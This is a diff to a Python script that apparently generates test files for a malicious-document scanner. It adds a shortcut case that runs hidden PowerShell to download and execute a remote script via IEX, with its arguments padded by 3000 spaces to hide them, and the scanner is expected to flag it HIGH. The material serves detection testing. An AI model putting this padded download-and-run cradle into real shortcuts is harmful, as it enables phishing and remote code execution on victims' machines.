@@ -370,6 +370,13 @@ def gen():
         r"\\docscan-test.invalid\share\update.exe", ""))
     created.append("lnk_remote_exec.lnk")
 
+    # 10c. the arguments padded with 3000 spaces (a phishing trick: the command sits past what the properties
+    # dialog and a short buffer show) -> HIGH, the same as without the padding
+    open(os.path.join(OUT, "lnk_padded_args.lnk"), "wb").write(build_lnk(
+        r"C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe",
+        " " * 3000 + "-WindowStyle Hidden -Command IEX (New-Object Net.WebClient).DownloadString('%s/a.ps1')" % TEST_URL))
+    created.append("lnk_padded_args.lnk")
+
     # 11. Suspicious macro (benign body, inert strings)
     src1 = ('Attribute VB_Name = "Module1"\r\n'
             'Sub AutoOpen()\r\n'
